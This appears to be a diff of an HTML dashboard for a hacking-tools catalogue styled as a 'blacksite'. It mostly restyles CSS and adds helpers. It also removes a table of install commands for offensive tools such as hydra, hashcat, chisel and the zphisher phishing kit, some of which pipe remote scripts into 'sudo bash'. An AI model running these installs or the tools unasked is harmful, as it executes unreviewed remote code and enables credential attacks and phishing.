@@ -34,12 +34,7 @@
             --accent-glow: rgba(0, 255, 170, 0.32);
         }
 
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-            user-select: none;
-        }
+        * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; }
 
         body {
             background: radial-gradient(circle at top, #0c1524 0%, var(--bg-base) 65%);
@@ -73,464 +68,109 @@
             flex-wrap: wrap;
             padding: 8px 16px;
             gap: 10px;
-            flex-shrink: 0;
         }
 
-        .cyber-logo {
-            font-size: 1.08rem;
-            font-weight: 700;
-            letter-spacing: 0.8px;
-            color: #fff;
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            flex-wrap: wrap;
-        }
-
+        .cyber-logo { font-size: 1.08rem; font-weight: 700; letter-spacing: 0.8px; color: #fff; display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
         .cyber-logo span { color: var(--accent); font-size: 0.85rem; }
 
-        .theater-switch {
-            display: flex;
-            gap: 4px;
-            background: #04070d;
-            padding: 4px;
-            border: 1px solid var(--border);
-            border-radius: 4px;
-        }
+        .theater-switch { display: flex; gap: 4px; background: #04070d; padding: 4px; border: 1px solid var(--border); border-radius: 4px; }
+        .theater-btn { background: transparent; border: 1px solid transparent; color: var(--text-muted); padding: 5px 10px; font-family: inherit; font-size: 0.72rem; font-weight: 600; cursor: pointer; border-radius: 3px; white-space: nowrap; }
+        .theater-btn.active { color: #fff; background: var(--accent-dim); border-color: var(--accent); box-shadow: 0 0 10px var(--accent-glow); }
 
-        .theater-btn {
-            background: transparent;
-            border: 1px solid transparent;
-            color: var(--text-muted);
-            padding: 5px 10px;
-            font-family: inherit;
-            font-size: 0.72rem;
-            font-weight: 600;
-            cursor: pointer;
-            border-radius: 3px;
-            white-space: nowrap;
-        }
-
-        .theater-btn.active {
-            color: #fff;
-            background: var(--accent-dim);
-            border-color: var(--accent);
-            box-shadow: 0 0 10px var(--accent-glow);
-        }
-
-        .header-telemetry {
-            display: flex;
-            align-items: center;
-            flex-wrap: wrap;
-            gap: 10px;
-            font-size: 0.74rem;
-        }
+        .header-telemetry { display: flex; align-items: center; flex-wrap: wrap; gap: 10px; font-size: 0.74rem; }
         .telemetry-item { color: var(--text-muted); white-space: nowrap; }
         .telemetry-item b { color: var(--accent); }
+        .sound-toggle, .clearance-badge { font-size: 0.72rem; padding: 4px 9px; border: 1px solid var(--border); background: var(--accent-dim); color: #fff; cursor: pointer; white-space: nowrap; border-radius: 3px; }
 
-        .sound-toggle, .clearance-badge {
-            font-size: 0.72rem;
-            padding: 4px 9px;
-            border: 1px solid var(--border);
-            background: var(--accent-dim);
-            color: #fff;
-            cursor: pointer;
-            white-space: nowrap;
-            border-radius: 3px;
-        }
-
-        .workspace {
-            flex: 1;
-            display: grid;
-            grid-template-columns: minmax(300px, 370px) minmax(0, 1fr) minmax(280px, 340px);
-            gap: 14px;
-            padding: 14px;
-            min-height: 0;
-        }
-
-        .panel {
-            background: var(--bg-panel);
-            border: 1px solid var(--border);
-            border-radius: 6px;
-            display: flex;
-            flex-direction: column;
-            min-width: 0;
-            overflow: hidden;
-        }
-
+        .workspace { flex: 1; display: grid; grid-template-columns: minmax(300px, 370px) minmax(0, 1fr) minmax(280px, 340px); gap: 14px; padding: 14px; min-height: 0; }
+        .panel { background: var(--bg-panel); border: 1px solid var(--border); border-radius: 6px; display: flex; flex-direction: column; min-width: 0; overflow: hidden; }
         .sidebar { padding: 12px; gap: 10px; }
-
-        .sidebar-meta {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 8px;
-            font-size: 0.7rem;
-            color: var(--text-muted);
-            padding: 2px 2px 4px;
-        }
+        .sidebar-meta { display: flex; align-items: center; justify-content: space-between; gap: 8px; font-size: 0.7rem; color: var(--text-muted); padding: 2px 2px 4px; }
         .sidebar-meta b { color: var(--accent); }
-
-        .search-box {
-            background: #040811;
-            border: 1px solid var(--border);
-            color: var(--text-main);
-            font-family: inherit;
-            padding: 9px 12px;
-            font-size: 0.84rem;
-            outline: none;
-            width: 100%;
-            border-radius: 4px;
-        }
+        .search-box { background: #040811; border: 1px solid var(--border); color: var(--text-main); font-family: inherit; padding: 9px 12px; font-size: 0.84rem; outline: none; width: 100%; border-radius: 4px; }
         .search-box:focus { border-color: var(--accent); }
-
         .category-filters { display: flex; gap: 5px; flex-wrap: wrap; }
+        .filter-btn { background: transparent; border: 1px solid var(--border); color: var(--text-muted); padding: 4px 8px; font-size: 0.7rem; font-weight: 500; cursor: pointer; border-radius: 3px; }
+        .filter-btn.active, .filter-btn:hover { color: var(--accent); border-color: var(--accent); background: var(--accent-dim); }
 
-        .filter-btn {
-            background: transparent;
-            border: 1px solid var(--border);
-            color: var(--text-muted);
-            padding: 4px 8px;
-            font-size: 0.7rem;
-            font-weight: 500;
-            cursor: pointer;
-            border-radius: 3px;
-        }
-        .filter-btn.active, .filter-btn:hover {
-            color: var(--accent);
-            border-color: var(--accent);
-            background: var(--accent-dim);
-        }
-
-        .tool-list {
-            flex: 1;
-            max-height: 540px;
-            overflow-y: auto;
-            overscroll-behavior: contain;
-            -webkit-overflow-scrolling: touch;
-            display: flex;
-            flex-direction: column;
-            gap: 6px;
-        }
-
-        .section-tag {
-            font-size: 0.68rem;
-            font-weight: 700;
-            color: var(--accent);
-            letter-spacing: 1.2px;
-            margin: 8px 0 2px;
-        }
-
-        .tool-card {
-            position: relative;
-            background: var(--bg-card);
-            border: 1px solid var(--border);
-            padding: 10px 11px;
-            display: flex;
-            align-items: flex-start;
-            gap: 10px;
-            cursor: pointer;
-            border-radius: 4px;
-            min-width: 0;
-            transition: border-color 0.12s ease, background 0.12s ease;
-            will-change: border-color, background;
-        }
-        .tool-card:hover { transform: none; }
-        .tool-card.active {
-            background: var(--bg-card-hover);
-            border-color: var(--accent);
-            box-shadow: inset 3px 0 0 var(--accent), 0 0 12px var(--accent-glow);
-        }
-
-        .tool-badge {
-            font-size: 0.68rem;
-            font-weight: 700;
-            padding: 2px 6px;
-            border: 1px solid currentColor;
-            min-width: 48px;
-            text-align: center;
-            flex-shrink: 0;
-            border-radius: 3px;
-        }
-
+        .tool-list { flex: 1; max-height: 540px; overflow-y: auto; overscroll-behavior: contain; display: flex; flex-direction: column; gap: 6px; }
+        .section-tag { font-size: 0.68rem; font-weight: 700; color: var(--accent); letter-spacing: 1.2px; margin: 8px 0 2px; }
+        .tool-card { position: relative; background: var(--bg-card); border: 1px solid var(--border); padding: 10px 11px; display: flex; align-items: flex-start; gap: 10px; cursor: pointer; border-radius: 4px; min-width: 0; }
+        .tool-card.active { background: var(--bg-card-hover); border-color: var(--accent); box-shadow: inset 3px 0 0 var(--accent), 0 0 12px var(--accent-glow); }
+        .tool-badge { font-size: 0.68rem; font-weight: 700; padding: 2px 6px; border: 1px solid currentColor; min-width: 48px; text-align: center; flex-shrink: 0; border-radius: 3px; }
         .tool-main { flex: 1; min-width: 0; display: flex; flex-direction: column; gap: 4px; }
         .tool-top { display: flex; align-items: center; justify-content: space-between; gap: 6px; }
         .tool-title { font-size: 0.8rem; font-weight: 500; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
-
-        .tool-tags {
-            display: flex;
-            align-items: center;
-            gap: 5px;
-            flex-wrap: wrap;
-            font-size: 0.64rem;
-            color: var(--text-muted);
-        }
-
+        .tool-tags { display: flex; align-items: center; gap: 5px; flex-wrap: wrap; font-size: 0.64rem; color: var(--text-muted); }
         .risk-pill { padding: 1px 5px; border-radius: 2px; border: 1px solid var(--border); font-weight: 700; }
         .risk-crit { color: var(--accent); border-color: var(--accent); background: var(--accent-dim); }
         .risk-high { color: var(--amber); border-color: rgba(255, 183, 0, 0.45); }
-        .risk-med  { color: var(--cyan); border-color: rgba(0, 242, 255, 0.35); }
-
-        .pin-btn {
-            background: transparent;
-            border: none;
-            color: var(--text-muted);
-            font-size: 0.85rem;
-            cursor: pointer;
-            line-height: 1;
-            padding: 0 2px;
-        }
+        .risk-med { color: var(--cyan); border-color: rgba(0, 242, 255, 0.35); }
+        .pin-btn { background: transparent; border: none; color: var(--text-muted); font-size: 0.85rem; cursor: pointer; line-height: 1; padding: 0 2px; }
         .pin-btn.pinned { color: var(--amber); }
 
         .terminal-panel { padding: 14px; gap: 10px; }
-
-        .terminal-top-bar {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            flex-wrap: wrap;
-            border-bottom: 1px solid var(--border);
-            padding-bottom: 10px;
-            gap: 8px;
-        }
-
-        .terminal-label {
-            font-size: 0.86rem;
-            color: var(--accent);
-            font-weight: 700;
-            letter-spacing: 0.4px;
-            overflow-wrap: anywhere;
-            min-width: 0;
-            flex: 1 1 200px;
-        }
-
+        .terminal-top-bar { display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; border-bottom: 1px solid var(--border); padding-bottom: 10px; gap: 8px; }
+        .terminal-label { font-size: 0.86rem; color: var(--accent); font-weight: 700; letter-spacing: 0.4px; overflow-wrap: anywhere; min-width: 0; flex: 1 1 200px; }
         .terminal-actions { display: flex; gap: 6px; flex-wrap: wrap; }
-
-        .action-btn {
-            background: transparent;
-            color: var(--text-main);
-            border: 1px solid var(--border);
-            padding: 6px 10px;
-            font-family: inherit;
-            font-size: 0.72rem;
-            font-weight: 500;
-            cursor: pointer;
-            border-radius: 3px;
-            white-space: nowrap;
-        }
-        .action-btn.green, .action-btn:hover {
-            border-color: var(--accent);
-            background: var(--accent-dim);
-            color: #fff;
-        }
-
+        .action-btn { background: transparent; color: var(--text-main); border: 1px solid var(--border); padding: 6px 10px; font-family: inherit; font-size: 0.72rem; font-weight: 500; cursor: pointer; border-radius: 3px; white-space: nowrap; }
+        .action-btn.green, .action-btn:hover { border-color: var(--accent); background: var(--accent-dim); color: #fff; }
         .phase-tabs { display: flex; gap: 6px; flex-wrap: wrap; }
+        .phase-tab { background: transparent; border: 1px solid var(--border); color: var(--text-muted); padding: 6px 10px; font-family: inherit; font-size: 0.74rem; font-weight: 600; cursor: pointer; border-radius: 3px; flex: 1 1 auto; text-align: center; }
+        .phase-tab.active { color: var(--accent); border-color: var(--accent); background: var(--accent-dim); }
 
-        .phase-tab {
-            background: transparent;
-            border: 1px solid var(--border);
-            color: var(--text-muted);
-            padding: 6px 10px;
-            font-family: inherit;
-            font-size: 0.74rem;
-            font-weight: 600;
-            cursor: pointer;
-            border-radius: 3px;
-            flex: 1 1 auto;
-            text-align: center;
-        }
-        .phase-tab.active {
-            color: var(--accent);
-            border-color: var(--accent);
-            background: var(--accent-dim);
-        }
-
-        .terminal-screen,
-        .cmd-input,
-        .radar-meta,
-        .footer-status,
-        #utcClock {
-            font-family: 'JetBrains Mono', ui-monospace, monospace;
-            font-variant-numeric: tabular-nums;
-        }
-
-        .terminal-screen {
-            flex: 1;
-            min-height: 240px;
-            max-height: 540px;
-            background: #03070d;
-            border: 1px solid var(--border);
-            padding: 14px;
-            overflow-y: auto;
-            color: #b7d2ea;
-            font-size: 0.82rem;
-            line-height: 1.6;
-            white-space: pre-wrap;
-            overflow-wrap: anywhere;
-            border-radius: 4px;
-        }
-
+        .terminal-screen, .cmd-input, .radar-meta, .footer-status, #utcClock { font-family: 'JetBrains Mono', ui-monospace, monospace; font-variant-numeric: tabular-nums; }
+        .terminal-screen { flex: 1; min-height: 240px; max-height: 540px; background: #03070d; border: 1px solid var(--border); padding: 14px; overflow-y: auto; color: #b7d2ea; font-size: 0.82rem; line-height: 1.6; white-space: pre-wrap; overflow-wrap: anywhere; border-radius: 4px; }
         .cmd-green { color: #00ffaa; font-weight: bold; }
         .cmd-comment { color: #5b7996; }
         .cmd-highlight { color: #00f2ff; }
         .cmd-amber { color: #ffb700; }
 
         .terminal-input-bar { display: flex; gap: 8px; }
-
-        .cmd-input {
-            flex: 1;
-            min-width: 0;
-            background: #03070d;
-            border: 1px solid var(--border);
-            color: var(--text-main);
-            padding: 9px 12px;
-            font-size: 0.82rem;
-            outline: none;
-            border-radius: 4px;
-        }
-
-        .exec-btn {
-            background: var(--accent-dim);
-            color: #fff;
-            border: 1px solid var(--accent);
-            padding: 8px 12px;
-            font-family: inherit;
-            font-weight: 700;
-            font-size: 0.74rem;
-            cursor: pointer;
-            border-radius: 4px;
-            white-space: nowrap;
-        }
+        .cmd-input { flex: 1; min-width: 0; background: #03070d; border: 1px solid var(--border); color: var(--text-main); padding: 9px 12px; font-size: 0.82rem; outline: none; border-radius: 4px; }
+        .exec-btn { background: var(--accent-dim); color: #fff; border: 1px solid var(--accent); padding: 8px 12px; font-family: inherit; font-weight: 700; font-size: 0.74rem; cursor: pointer; border-radius: 4px; white-space: nowrap; }
         .exec-btn.ghost { background: transparent; border-color: var(--border); color: var(--text-main); }
 
         .intel-panel { padding: 14px; gap: 12px; }
-        .intel-title {
-            font-size: 0.78rem;
-            font-weight: 600;
-            color: var(--accent);
-            border-bottom: 1px solid var(--border);
-            padding-bottom: 8px;
-            letter-spacing: 1px;
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-        }
-
-        .radar-box {
-            background: #040912;
-            border: 1px solid var(--border);
-            border-radius: 6px;
-            padding: 12px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            gap: 10px;
-        }
-
+        .intel-title { font-size: 0.78rem; font-weight: 600; color: var(--accent); border-bottom: 1px solid var(--border); padding-bottom: 8px; letter-spacing: 1px; display: flex; justify-content: space-between; align-items: center; }
+        .radar-box { background: #040912; border: 1px solid var(--border); border-radius: 6px; padding: 12px; display: flex; flex-direction: column; align-items: center; gap: 10px; }
         .radar-svg { width: 184px; height: 184px; max-width: 100%; }
         .radar-sweep { transform-origin: 92px 92px; animation: sweep 3.2s linear infinite; }
         .radar-sweep.paused { animation-play-state: paused; }
         @keyframes sweep { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
-
         .ping-ring { transform-origin: 92px 92px; animation: ping 2.4s ease-out infinite; opacity: 0; }
         .ping-ring.active { opacity: 1; }
-        @keyframes ping {
-            0% { transform: scale(0.18); opacity: 0.85; }
-            100% { transform: scale(1); opacity: 0; }
-        }
+        @keyframes ping { 0% { transform: scale(0.18); opacity: 0.85; } 100% { transform: scale(1); opacity: 0; } }
 
         .radar-controls { display: flex; gap: 8px; width: 100%; }
-        .radar-controls .primary-cta {
-            flex: 1;
-            background: var(--accent);
-            color: #04070d;
-            border-color: var(--accent);
-            box-shadow: 0 0 16px var(--accent-glow);
-            letter-spacing: 0.8px;
-        }
-        .radar-controls .primary-cta.is-tracking {
-            background: var(--accent-dim);
-            color: #fff;
-            box-shadow: 0 0 10px var(--accent-glow);
-        }
+        .radar-controls .primary-cta { flex: 1; background: var(--accent); color: #04070d; border-color: var(--accent); box-shadow: 0 0 16px var(--accent-glow); letter-spacing: 0.8px; }
+        .radar-controls .primary-cta.is-tracking { background: var(--accent-dim); color: #fff; box-shadow: 0 0 10px var(--accent-glow); }
         .radar-controls .is-hidden { display: none; }
 
-        .trust-banner {
-            width: 100%;
-            font-size: 0.68rem;
-            font-weight: 700;
-            text-align: center;
-            padding: 6px 8px;
-            border-radius: 4px;
-            border: 1px solid var(--border);
-            background: #070d18;
-            color: var(--text-muted);
-        }
+        .trust-banner { width: 100%; font-size: 0.68rem; font-weight: 700; text-align: center; padding: 6px 8px; border-radius: 4px; border: 1px solid var(--border); background: #070d18; color: var(--text-muted); }
         .trust-banner.ok { color: var(--green); border-color: rgba(0, 255, 170, 0.4); background: rgba(0, 255, 170, 0.08); }
         .trust-banner.warn { color: var(--amber); border-color: rgba(255, 183, 0, 0.45); background: rgba(255, 183, 0, 0.08); }
         .trust-banner.bad { color: var(--accent); border-color: var(--accent); background: var(--accent-dim); }
-
         .radar-actions { display: flex; gap: 8px; width: 100%; justify-content: space-between; align-items: center; font-size: 0.72rem; }
-
-        .radar-meta {
-            width: 100%;
-            font-size: 0.7rem;
-            display: grid;
-            gap: 5px;
-            color: var(--text-muted);
-            background: #070d18;
-            border: 1px solid var(--border);
-            border-radius: 4px;
-            padding: 9px;
-        }
+        .radar-meta { width: 100%; font-size: 0.7rem; display: grid; gap: 5px; color: var(--text-muted); background: #070d18; border: 1px solid var(--border); border-radius: 4px; padding: 9px; }
         .radar-meta > div { display: flex; justify-content: space-between; gap: 8px; }
         .radar-meta b { color: var(--text-main); text-align: right; word-break: break-word; }
 
-        .footer-status {
-            min-height: 34px;
-            background: #040810;
-            border-top: 1px solid var(--border);
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            flex-wrap: wrap;
-            padding: 6px 16px;
-            gap: 8px;
-            font-size: 0.7rem;
-            color: var(--text-muted);
-            flex-shrink: 0;
-        }
+        .footer-status { min-height: 34px; background: #040810; border-top: 1px solid var(--border); display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; padding: 6px 16px; gap: 8px; font-size: 0.7rem; color: var(--text-muted); }
         .footer-status span { color: var(--accent); }
 
-        @media (max-width: 1080px) {
-            body { overflow-y: auto; }
-            .workspace { grid-template-columns: 1fr; padding: 10px; gap: 10px; }
-            .tool-list { max-height: 260px; }
-            .terminal-screen { max-height: 320px; }
-        }
-
-        @media (max-width: 600px) {
-            .cyber-header { padding: 8px 10px; }
-            .cyber-logo span:last-child { display: none; }
-            .theater-switch { width: 100%; justify-content: space-between; }
-            .theater-btn { flex: 1; text-align: center; padding: 6px 4px; }
-            .header-telemetry { width: 100%; justify-content: space-between; }
-            .terminal-input-bar { flex-direction: column; }
-            .radar-controls .exec-btn { width: auto; }
-            .terminal-input-bar .exec-btn { width: 100%; }
-        }
+        @media (max-width: 1080px) { body { overflow-y: auto; } .workspace { grid-template-columns: 1fr; padding: 10px; gap: 10px; } .tool-list { max-height: 260px; } .terminal-screen { max-height: 320px; } }
+        @media (max-width: 600px) { .cyber-header { padding: 8px 10px; } .theater-switch { width: 100%; justify-content: space-between; } .theater-btn { flex: 1; text-align: center; padding: 6px 4px; } .header-telemetry { width: 100%; justify-content: space-between; } .terminal-input-bar { flex-direction: column; } .terminal-input-bar .exec-btn { width: 100%; } }
     </style>
 </head>
 <body class="theater-red">
     <header class="cyber-header">
         <div class="cyber-logo">DARK CYBER XZ <span>// BLACKSITE</span></div>
-
         <div class="theater-switch">
             <button class="theater-btn active" data-theater="red" onclick="setTheater('red')">RED HAT</button>
             <button class="theater-btn" data-theater="black" onclick="setTheater('black')">BLACK HAT</button>
             <button class="theater-btn" data-theater="white" onclick="setTheater('white')">WHITE HAT</button>
         </div>
-
         <div class="header-telemetry">
             <div class="telemetry-item">TIME: <b id="utcClock">00:00:00 UTC</b></div>
             <button class="sound-toggle" id="soundBtn" onclick="toggleAudio()">AUDIO: [ON]</button>
@@ -550,7 +190,7 @@
             </div>
             <div class="sidebar-meta">
                 <span>ACTIVE THEATER: <b id="sidebarTheater">RED HAT</b></span>
-                <span id="sidebarShown">0 / 28</span>
+                <span id="sidebarShown">0 / 78</span>
             </div>
             <div class="tool-list" id="toolListContainer"></div>
         </aside>
@@ -565,15 +205,12 @@
                     <button class="action-btn" onclick="exportAsMarkdown()">EXPORT .MD</button>
                 </div>
             </div>
-
             <div class="phase-tabs">
                 <button class="phase-tab active" data-phase="setup" onclick="switchPhase('setup')">[1. SETUP]</button>
                 <button class="phase-tab" data-phase="exploit" onclick="switchPhase('exploit')">[2. EXPLOIT]</button>
                 <button class="phase-tab" data-phase="impact" onclick="switchPhase('impact')">[3. IMPACT]</button>
             </div>
-
             <div class="terminal-screen" id="terminalScreen"></div>
-
             <div class="terminal-input-bar">
                 <input type="text" id="cmdInput" class="cmd-input" placeholder="Try: simulate, radar, radar stop, clear, help...">
                 <button class="exec-btn" onclick="executeManualCommand()">EXECUTE</button>
@@ -657,6 +294,35 @@
         let lastGeocodeKey = '';
         let lastGeocodeLabel = '';
 
+        function escapeHtml(str) {
+            return String(str ?? '')
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;');
+        }
+
+        async function writeClipboard(text) {
+            try {
+                if (navigator.clipboard?.writeText) {
+                    await navigator.clipboard.writeText(text);
+                    return true;
+                }
+            } catch (_) {}
+            try {
+                const ta = document.createElement('textarea');
+                ta.value = text;
+                ta.style.position = 'fixed';
+                ta.style.opacity = '0';
+                document.body.appendChild(ta);
+                ta.select();
+                const ok = document.execCommand('copy');
+                document.body.removeChild(ta);
+                return ok;
+            } catch (_) {
+                return false;
+            }
+        }
+
         function playTone(freq, type, duration, vol = 0.05) {
             if (!audioEnabled) return;
             try {
@@ -671,7 +337,7 @@
                 gain.connect(audioCtx.destination);
                 osc.start();
                 osc.stop(audioCtx.currentTime + duration);
-            } catch (e) {}
+            } catch (_) {}
         }
 
         function playBlip() { playTone(1200, 'sine', 0.04, 0.03); }
@@ -714,282 +380,308 @@
             27: { risk: 'MED',  tag: 'NSM / ZEEK' }
         };
 
-            const dxToolContract = {
-        "kerbrute":   { setup: "sudo apt-get update && (sudo apt-get install -y kerbrute || (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/ropnop/kerbrute@latest && grep -qs 'go/bin' ~/.bashrc || echo 'export PATH=\"$PATH:$HOME/go/bin\"' >> ~/.bashrc)", verify: "export PATH=\"$PATH:$HOME/go/bin\"; kerbrute version" },
-        "subfinder":  { setup: "sudo apt-get update && (sudo apt-get install -y subfinder || (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest && grep -qs 'go/bin' ~/.bashrc || echo 'export PATH=\"$PATH:$HOME/go/bin\"' >> ~/.bashrc)", verify: "export PATH=\"$PATH:$HOME/go/bin\"; subfinder -version" },
-        "amass":      { setup: "sudo apt-get update && (sudo apt-get install -y amass || (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/owasp-amass/amass/v4/...@master && grep -qs 'go/bin' ~/.bashrc || echo 'export PATH=\"$PATH:$HOME/go/bin\"' >> ~/.bashrc)", verify: "export PATH=\"$PATH:$HOME/go/bin\"; amass -version" },
-        "chisel":     { setup: "sudo apt-get update && (sudo apt-get install -y chisel || (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/jpillora/chisel@latest && grep -qs 'go/bin' ~/.bashrc || echo 'export PATH=\"$PATH:$HOME/go/bin\"' >> ~/.bashrc)", verify: "export PATH=\"$PATH:$HOME/go/bin\"; chisel --version" },
-        "gobuster":   { setup: "sudo apt-get update && (sudo apt-get install -y gobuster || (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/OJ/gobuster/v3@latest && grep -qs 'go/bin' ~/.bashrc || echo 'export PATH=\"$PATH:$HOME/go/bin\"' >> ~/.bashrc)", verify: "export PATH=\"$PATH:$HOME/go/bin\"; gobuster version" },
-        "bloodhound": { setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install bloodhound-ce-python || (sudo mkdir -p /opt/bh && sudo chown -R $USER:$USER /opt/bh && python3 -m venv /opt/bh/.venv && /opt/bh/.venv/bin/pip install -q bloodhound-ce-python))", verify: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v bloodhound-python || /opt/bh/.venv/bin/bloodhound-python) --help | head -n 2" },
-        "prowler":    { setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install prowler || (sudo mkdir -p /opt/prowler && sudo chown -R $USER:$USER /opt/prowler && python3 -m venv /opt/prowler/.venv && /opt/prowler/.venv/bin/pip install -q prowler))", verify: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v prowler || /opt/prowler/.venv/bin/prowler) -v" },
-        "volatility": { setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install volatility3 || (sudo mkdir -p /opt/vol3 && sudo chown -R $USER:$USER /opt/vol3 && python3 -m venv /opt/vol3/.venv && /opt/vol3/.venv/bin/pip install -q volatility3))", verify: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v vol || /opt/vol3/.venv/bin/vol) -h | head -n 2" },
-        "sigma":      { setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install sigma-cli || (sudo mkdir -p /opt/sigma && sudo chown -R $USER:$USER /opt/sigma && python3 -m venv /opt/sigma/.venv && /opt/sigma/.venv/bin/pip install -q sigma-cli))", verify: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v sigma || /opt/sigma/.venv/bin/sigma) --version" },
-        "scoutsuite": { setup: "sudo apt-get update && sudo apt-get install -y python3-venv && sudo mkdir -p /opt/scout && sudo chown -R $USER:$USER /opt/scout && python3 -m venv /opt/scout/.venv && /opt/scout/.venv/bin/pip install -q scoutsuite", verify: "/opt/scout/.venv/bin/scout --version" },
-        "syft":       { setup: "sudo apt-get update && (sudo apt-get install -y syft || (sudo apt-get install -y curl && curl -sSfL https://raw.githubusercontent.com/anchore/syft/main/install.sh | sh -s -- -b /usr/local/bin))", verify: "syft version" },
-        "tetragon":   { setup: "sudo apt-get update && (sudo apt-get install -y tetragon || (sudo apt-get install -y curl && curl -sSfL https://raw.githubusercontent.com/cilium/tetragon/main/install.sh | sudo bash))", verify: "tetra version 2>/dev/null || tetragon --version" },
-        "radare2":    { setup: "sudo apt-get update && (sudo apt-get install -y radare2 || (sudo apt-get install -y git make gcc && sudo mkdir -p /opt/radare2 && sudo chown -R $USER:$USER /opt/radare2 && git clone --depth 1 https://github.com/radareorg/radare2.git /opt/radare2/src && /opt/radare2/src/sys/install.sh))", verify: "r2 -v | head -n 1" },
-        "zphisher":   { setup: "sudo apt-get update && sudo apt-get install -y git curl php unzip openssh-client && sudo mkdir -p /opt/zphisher && sudo chown -R $USER:$USER /opt/zphisher && git clone --depth 1 https://github.com/htr-tech/zphisher.git /opt/zphisher/repo && chmod +x /opt/zphisher/repo/zphisher.sh", verify: "php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh" },
-        "hydra":      { setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev", verify: "hydra -h | head -n 2" },
-        "john":       { setup: "sudo apt-get update && sudo apt-get install -y john libssl-dev yasm libgmp-dev", verify: "john --version" },
-        "hashcat":    { setup: "sudo apt-get update && sudo apt-get install -y hashcat ocl-icd-libopencl1 opencl-headers", verify: "hashcat --version" },
-        "nikto":      { setup: "sudo apt-get update && sudo apt-get install -y nikto perl libnet-ssleay-perl", verify: "nikto -Version | head -n 2" },
-        "socat":      { setup: "sudo apt-get update && sudo apt-get install -y socat openssl", verify: "socat -V | head -n 2" },
-        "burp":       { setup: "sudo apt-get update && sudo apt-get install -y default-jdk burpsuite", verify: "java -version 2>&1 | head -n 1 && command -v burpsuite" },
-        "zeek":       { setup: "sudo apt-get update && sudo apt-get install -y zeek", verify: "zeek --version" }
-    };
-    const dxVerifyById = {
-        0: "test -f ./dx08_query.py && python3 --version; echo 'DX08 local files checked (no public installer configured)'",
-        1: "msfconsole --version && msfdb status",
-        2: "sqlmap --version",
-        3: "php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh && echo 'Zphisher files present'",
-        4: "hydra -h 2>&1 | head -n 2 && test -e /usr/share/wordlists/rockyou.txt && echo 'rockyou present'",
-        5: "john --version",
-        6: "hashcat --version && hashcat -I",
-        7: "python3 --version && python3 -c 'import socket; print(\"socket module OK\")'",
-        8: "nc -h 2>&1 | head -n 2",
-        9: "socat -V 2>&1 | head -n 2 && openssl version",
-        10: "nmap --version | head -n 2 && ndiff --version",
-        11: "java -version 2>&1 | head -n 1 && command -v burpsuite",
-        12: "gobuster version && test -d /usr/share/seclists && echo 'SecLists present'",
-        13: "wireshark --version | head -n 1 && tshark --version | head -n 1",
-        14: "nikto -Version 2>&1 | head -n 2",
-        15: "test -x ~/tools/peass/linpeas.sh && echo 'LinPEAS present'",
-        16: "command -v sliver-client || command -v sliver",
-        17: "command -v proxy && ip tuntap help >/dev/null 2>&1; echo 'Check Ligolo binary separately'",
-        18: "command -v impacket-GetNPUsers || command -v GetNPUsers",
-        19: "test -x ./mythic-cli && ./mythic-cli version",
-        20: "nxc --version",
-        21: "command -v ghidra && r2 -v | head -n 1",
-        22: "certipy --version",
-        23: "pypykatz --help | head -n 2",
-        24: "falco --version",
-        25: "vol --help | head -n 2",
-        26: "dpkg-query -W wazuh-agent 2>/dev/null && systemctl is-enabled wazuh-agent 2>/dev/null || true",
-        27: "zeek --version",
-        28: "subfinder -version",
-        29: "amass -version",
-        30: "bloodhound-python --help | head -n 2",
-        31: "chisel --version",
-        32: "prowler -v",
-        33: "kerbrute version",
-        34: "ophcrack --version 2>&1 | head -n 2",
-        35: "objdump --version | head -n 1",
-        36: "tetra version 2>/dev/null || tetragon --version",
-        37: "fls -V",
-        38: "dnsx -version",
-        39: "echo 'PingCastle is a Windows/.NET tool; verify on a supported Windows host.'",
-        40: "ssh -V 2>&1",
-        41: "scout --version",
-        42: "trivy --version",
-        43: "faillock --help 2>&1 | head -n 2",
-        44: "argon2 -h 2>&1 | head -n 2",
-        45: "readelf --version | head -n 1",
-        46: "openssl version",
-        47: "jq --version",
-        48: "bpftool version",
-        49: "yara --version",
-        50: "sigma --version",
-        51: "suricata --build-info | head -n 3",
-        52: "syft version",
-        53: "httpx -version 2>&1 | head -n 2",
-        54: "klist --version 2>&1 | head -n 2",
-        55: "ufw version",
-        56: "aws --version",
-        57: "docker --version && docker info --format '{{.ServerVersion}}' 2>/dev/null || true",
-        58: "sshd -V 2>&1 | head -n 1",
-        59: "sha256sum --version | head -n 1",
-        60: "strings --version | head -n 1",
-        61: "openssl version",
-        62: "curl --version | head -n 1",
-        63: "auditctl -s",
-        64: "file --version | head -n 1",
-        65: "journalctl --version | head -n 1",
-        66: "tcpdump --version | head -n 2",
-        67: "cosign version",
-        68: "naabu -version",
-        69: "ldapsearch -VV 2>&1 | head -n 2",
-        70: "command -v proxychains4 || command -v proxychains",
